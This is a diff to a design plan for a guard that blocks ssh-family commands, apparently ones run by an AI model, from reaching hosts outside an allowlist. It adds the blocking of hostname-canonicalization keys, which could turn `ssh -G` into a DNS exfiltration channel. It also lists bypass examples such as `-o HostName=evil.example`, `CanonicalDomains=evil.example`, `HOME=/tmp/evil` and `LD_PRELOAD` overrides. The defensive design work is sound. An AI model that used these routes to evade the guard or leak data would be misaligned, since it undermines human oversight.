@@ -61,7 +61,10 @@ below; the registration is also stated as a firm Dependency). Concretely:
    directory, and the bounded ProxyJump depth/cycle policy. Fold the `-J`
    jump hops into this same resolve-then-require pass (removing the immediate per-hop
    `_require_lab` call) so a jump-host alias is resolved too. Add `KnownHostsCommand`
-   to the refused command-executing `-o` regex. Fall back to the current literal
+   to the refused command-executing `-o` regex, and refuse the hostname-
+   canonicalization keys (`CanonicalizeHostname` ≠ `no`, `CanonicalDomains`,
+   `CanonicalizePermittedCNAMEs`) on the command line and in the config scan, so the
+   resolver's own `ssh -G` performs no canonicalization DNS lookup. Fall back to the current literal
    match **only** in the narrow cases of the failure-mode contract table: a
    path-qualified or untrusted resolver `ssh` (including an ssh-family name whose
    lookup a preceding `hash` builtin redefined), a privilege-changing wrapper, a
@@ -108,8 +111,10 @@ below; the registration is also stated as a firm Dependency). Concretely:
    earlier on the same line (blocked), ProxyJump cycle/depth exhaustion
    (blocked), a user-qualified destination whose `Match user` route is
    non-allowlisted (blocked), a loader/helper environment override
-   (`LD_PRELOAD`/`SSH_ASKPASS`, blocked), an over-broad `Include` exceeding the
-   scan's breadth caps (blocked), a resolution failure carrying a
+   (`LD_PRELOAD`/`SSH_ASKPASS`, blocked), hostname canonicalization refused on the
+   command line (`-o CanonicalizeHostname=yes -o CanonicalDomains=`) and detected
+   in the config scan (both blocked, no `ssh -G` run), an over-broad `Include`
+   exceeding the scan's breadth caps (blocked), a resolution failure carrying a
    host/config-selecting override (blocked), an `env -u` of a refused name
    (blocked), the ssh command's own redirection into the config chain and an
    earlier `scp`/`rsync` writing into it (blocked), a user-qualified
@@ -494,10 +499,17 @@ Behaviour, in order:
    file the scanner could not locate. (A command-line `-F` value carrying an
    unquoted `$VAR`/`${…}` the shell would expand is likewise treated as content
    uncertainty and blocks, since the scanner does not reproduce shell parameter
-   expansion.) The
+   expansion.) The command-executing
    directives are: `Match exec`,
    `ProxyCommand` (not `none`), `LocalCommand`, `PermitLocalCommand yes` and
-   `KnownHostsCommand`. The scan has three outcomes — a detected directive
+   `KnownHostsCommand`. The scan blocks on one further group that is **not**
+   command-executing but makes `ssh -G` itself perform network I/O —
+   `CanonicalizeHostname` set to other than `no`, and
+   `CanonicalDomains`/`CanonicalizePermittedCNAMEs` — because OpenSSH canonicalizes
+   the hostname (a DNS lookup per `CanonicalDomains` suffix) before `ssh -G` dumps
+   the config, so a config enabling canonicalization would make the resolver's own
+   `ssh -G` query an attacker-chosen domain (see the canonicalization exception
+   under "Faithful resolution"). The scan has three outcomes — a detected directive
    blocks, any content uncertainty blocks, and only a genuinely absent config
    chain falls back to the literal match — because returning `[token]` is
    **not** safe unless the chain is proven to hold nothing:
@@ -571,8 +583,8 @@ Behaviour, in order:
    **nothing** in the effective config could rewrite the destination. Two
    conditions each defeat that, and either one makes a failure block:
    - **A host/config-selecting override on the command line.** `-F`, a `-l`/`user@`,
-     or a host-selecting `-o` (`HostName`, `Port`, `User`, `HostKeyAlias`,
-     `CanonicalizeHostname`, …) redirects the effective destination, so returning
+     or a host-selecting `-o` (`HostName`, `Port`, `User`, `HostKeyAlias`, …)
+     redirects the effective destination, so returning
      `[amd-halo]` for `ssh -o HostName=evil.example amd-halo` would let
      `_require_lab` clear the allowlisted literal while the real ssh connects to
      `evil.example` — the exact hole the forwarding contract exists to close,
@@ -720,6 +732,7 @@ reconstructed from the prose.
 | Command-executing `-o` (`ProxyCommand`/`ProxyJump`/`LocalCommand`/`PermitLocalCommand`/`KnownHostsCommand`), `scp -S`, rsync transport flags | **Block** (before resolution) | Faithful resolution |
 | Config-source `-o` key (`Include`) that adds an unscanned config file | **Block** (before resolution) | Faithful resolution |
 | Command-executing directive detected in a readable config | **Block** | Step 3 |
+| Canonicalization enabled — `-o CanonicalizeHostname=`(≠`no`)/`CanonicalDomains=`/`CanonicalizePermittedCNAMEs=` on the line, or those keys in a scanned config (resolver `ssh -G` would perform DNS to an unallowlisted domain) | **Block** | Faithful resolution / Step 3 |
 | Reachable config present but unreadable/unparseable, or an un-followable / token / `${ENV}` / over-depth `Include` | **Block** | Step 3 |
 | Config chain written earlier on the same line — incl. an absolute-`Include` target and a config-writing command substitution (TOCTOU) | **Block** | Config-chain modification |
 | `getpwuid(getuid())` unresolvable, or a relative `-F`/config path with unknown cwd | **Block** | Steps 3-4 (`require_cwd`) |
@@ -1139,8 +1152,8 @@ and `scp f amd-halo-ci:/x -o HostName=amd-halo` (blocked as ambiguous).
   (so its argument is not misparsed) but never passed to `ssh -G`.
 - Every `-o <key>=<value>` whose `<key>` is **not** in the rejected set below.
   This deliberately forwards *all* host/config-selecting keys — `HostName`,
-  `Port`, `User`, `HostKeyAlias`, `CanonicalizeHostname`, `CanonicalDomains`, and
-  any other — rather than an allow-enumerated subset, because under-forwarding is
+  `Port`, `User`, `HostKeyAlias`, and any other not carved out below — rather
+  than an allow-enumerated subset, because under-forwarding is
   the risk: dropping `-o HostName=` reopens the `ssh -o HostName=evil.example
   amd-halo` hole (the guard would resolve `amd-halo` while the real ssh connects to
   `evil.example`). Forwarding a host/config-*selecting* `-o` to `ssh -G` can only
@@ -1166,6 +1179,31 @@ and `scp f amd-halo-ci:/x -o HostName=amd-halo` (blocked as ambiguous).
   and any future file-adding `-o` key joins this refused set. A refused
   config-source `-o` blocks, like a routing `-o`.
 
+  **Exception — the hostname-canonicalization keys are rejected, not forwarded
+  (review follow-up).** `CanonicalizeHostname` (`yes`/`always`) and
+  `CanonicalDomains` are host/config-*selecting* in that they change which
+  `HostName` ssh ends up with, but they are not inert to *resolution* the way the
+  other selecting keys are. OpenSSH performs hostname canonicalization —
+  appending each `CanonicalDomains` suffix and doing a DNS lookup to test it —
+  **before** `ssh -G` dumps the effective config, and `ssh -G` runs that step. So
+  forwarding an attacker's `-o CanonicalizeHostname=yes -o CanonicalDomains=evil.example`
+  (or honouring the same keys found in the scanned config) would make the
+  **resolver's own** `ssh -G` issue DNS queries for `<alias>.evil.example` —
+  network activity to an endpoint the guard never allowlist-checks, and a channel
+  an assistant can encode data into. That is a resolution-time vector the base
+  branch does not have (it runs no `ssh -G` at all), so the "no new vector" claim
+  fails unless resolution performs no canonicalization. The resolver therefore
+  **refuses**, before resolution, a command-line `-o CanonicalizeHostname=` set to
+  anything but `no`, and any `-o CanonicalDomains=` or
+  `-o CanonicalizePermittedCNAMEs=` (a block, like a routing `-o`); and the step-3
+  scan adds the same keys to the directives it blocks on, so a config that enables
+  canonicalization blocks the command rather than being resolved through a
+  DNS-performing `ssh -G`. Forcing `-o CanonicalizeHostname=no` on the resolver
+  call instead was rejected: a command-line `no` would suppress a canonicalization
+  the real ssh still performs, so the resolver could clear an allowlisted host
+  while the real ssh canonicalizes to a different, unchecked one — not fail-closed.
+  Blocking is. (Open question #11.)
+
 **Rejected before resolution (raise a block; never forwarded) — case-insensitive,
 both spellings:**
 
@@ -1175,6 +1213,11 @@ both spellings:**
 - `-o KnownHostsCommand=…` — command execution during host-key lookup (to be
   **added** to the existing refusal regex; it is a command-executing `-o` form the
   current regex misses).
+- `-o CanonicalizeHostname=` (any value but `no`), `-o CanonicalDomains=…` and
+  `-o CanonicalizePermittedCNAMEs=…` — hostname canonicalization, which makes the
+  resolver's own `ssh -G` perform a DNS lookup per suffix during resolution (see
+  the canonicalization exception above). Refused before resolution and blocked in
+  the step-3 config scan.
 - `-J <hops>` — **not** rejected, and **no longer** matched by the immediate
   per-hop `_require_lab` loop (that call is removed — see the `_check_ssh_family`
   change above). Each hop is collected into the destination list and expanded
@@ -1389,6 +1432,18 @@ new path that executes an assistant-controlled command; it only ever *adds* a bl
 (a bad HostName, ProxyJump, ProxyCommand, or a command-executing config directive) or
 defers to the literal match it replaces.
 
+A second resolution-time vector is closed the same way (review follow-up): with
+`CanonicalizeHostname` enabled, `ssh -G` canonicalizes the destination — a DNS
+lookup against each `CanonicalDomains` suffix — **before** it dumps the config, so
+an attacker's canonicalization keys, on the command line or in the scanned config,
+would make the resolver's own `ssh -G` query an attacker-chosen domain (a network
+channel the base branch, which runs no `ssh -G`, does not open). The resolver
+refuses those keys on the command line and the step-3 scan blocks a config that
+enables canonicalization, so `ssh -G` never performs that lookup; see the
+canonicalization exception under "Faithful resolution" and Open question #11. With
+both the command-execution and the canonicalization paths blocked, `ssh -G`
+performs no network I/O to an unallowlisted endpoint during resolution.
+
 ### Testing seam
 
 The tests need deterministic `ssh -G` output without a real SSH config. The
@@ -1468,6 +1523,13 @@ A reviewer confirms the task is done when:
   `-o ProxyCommand=…`, `-o ProxyJump=…`, `-o LocalCommand=…`,
   `-o PermitLocalCommand=yes`, and the newly-added `-o KnownHostsCommand=…`, in both
   the separate and attached spellings and case-insensitively.
+- Hostname canonicalization is **refused before resolution** and **detected in the
+  config scan**, so the resolver's `ssh -G` never performs a canonicalization DNS
+  lookup: `ssh -o CanonicalizeHostname=yes -o CanonicalDomains=evil.example
+  amd-halo-ci` is **blocked** (both spellings, case-insensitively), and
+  `ssh amd-halo-ci` whose scanned config carries `CanonicalizeHostname yes` with a
+  `CanonicalDomains` is **blocked** with no `ssh -G` run — tested so that a fake
+  `ssh` that would record any DNS query it was asked to make records none.
 - A command-scoped environment override that selects the config or binary, or
   that alters the `ssh` process, is **blocked**: `HOME=/tmp/evil ssh amd-halo`,
   `PATH=/tmp ssh amd-halo`, and a loader/helper override such as
@@ -1579,7 +1641,14 @@ A reviewer confirms the task is done when:
   allow — while an allowlisted literal under the same redefinition
   (`hash -p /tmp/ssh ssh; ssh amd-halo`) stays allowed exactly as on the base
   branch (the which-binary-runs gap of Open question #2 is unchanged).
-- A command-line `-F` path is expanded by the layer the shell's quoting selects,
+- Command-line `-F` tilde handling follows the resolution the approver chooses for
+  Open question #9, so this criterion is **contingent**, not fixed. It states the
+  **Resolution A** (quote-aware) behaviour; if **Resolution B** is chosen it is
+  replaced by a single case — "any tilde-bearing command-line `-F`
+  (`ssh -F ~/.ssh/alt amd-halo-ci`, quoted or not) **blocks** as content
+  uncertainty" — and the two Resolution-A cases below do not apply. The tests
+  target only the resolution that is selected, never both. **Under Resolution A:** a
+  command-line `-F` path is expanded by the layer the shell's quoting selects,
   not unconditionally via the passwd home: an unquoted `ssh -F ~/.ssh/alt
   amd-halo-ci` is scanned at the path the command's inherited `HOME` expands `~`
   to — the same file the real `ssh` reads, since the shell did that expansion —
@@ -2197,7 +2266,21 @@ should decide deliberately.
     First, a build that stores the path unusually (split strings, compressed
     sections), an unrelated extra string ending in `/ssh` or `/ssh_config`, or an
     install prefix with no table entry puts every alias on that node back to
-    today's literal behaviour. Second, the table's starting entries (`/usr/`,
+    today's literal behaviour. A subtler case the approver should weigh (review
+    follow-up): because the match the scan requires is **equality with the table's
+    entry**, the scan can *confirm* the table but cannot *prove* the binary uses
+    that path. If a build stores its real compiled path in a form the byte search
+    misses (split or relocated) while an unrelated embedded string happens to equal
+    the table's entry for the prefix, the scan accepts the table path even though
+    `ssh -G` reads the real one — and a `Match exec` in that unscanned real file
+    would then run. This only bites when the table is already wrong for the node (a
+    `/usr/` build with a non-default `sysconfdir`), so the **table's per-node
+    correctness, not the binary scan, is the load-bearing assurance**: the scan is a
+    confirmation, not independent proof. That is why confirming the table entries
+    against the lab nodes' binaries (below) is a hard prerequisite, and why the
+    approver may instead prefer to treat the static search as unproven — resolving
+    only when the path can be established another way, or not at all on a node whose
+    build does not match the table. Second, the table's starting entries (`/usr/`,
     `/opt/homebrew/`, `/opt/local/`) are taken from those packagers' default
     `sysconfdir` and must be confirmed against the lab nodes' actual
     `ssh`/`scp`/`sftp` binaries (stock `/usr/bin` on macOS and Linux, and Homebrew)
@@ -2217,6 +2300,22 @@ should decide deliberately.
     literal-matched here, so `sftp -S /tmp/x amd-halo` stays allowed as on the base
     branch; refusing them like `scp -S` would close that pre-existing gap at the
     cost of a behaviour change.
+11. **How should hostname canonicalization be handled — block, or disable in the
+    resolver?** `CanonicalizeHostname yes`/`always` with `CanonicalDomains` makes
+    OpenSSH — and therefore `ssh -G`, which runs the step before it dumps the
+    config — perform a DNS lookup per suffix. The plan's answer is fail-closed:
+    refuse the canonicalization keys on the command line and block a config that
+    enables canonicalization (see the canonicalization exception under "Faithful
+    resolution" and the step-3 scan), so the resolver's `ssh -G` never issues those
+    lookups. The cost is that a lab node whose real config legitimately uses
+    canonicalization would have every ssh-family command blocked — the same
+    usability trade-off as Open questions #1 and #4. The alternative of forcing
+    `-o CanonicalizeHostname=no` on the resolver call is rejected in the plan as not
+    fail-closed: the resolver would then resolve under a different hostname than the
+    real ssh (which still canonicalizes), and could clear an allowlisted host while
+    the real ssh canonicalizes to an unchecked one. The approver should confirm
+    blocking is the right choice, informed by how often lab nodes enable
+    canonicalization.
 
 ## Estimated complexity
 
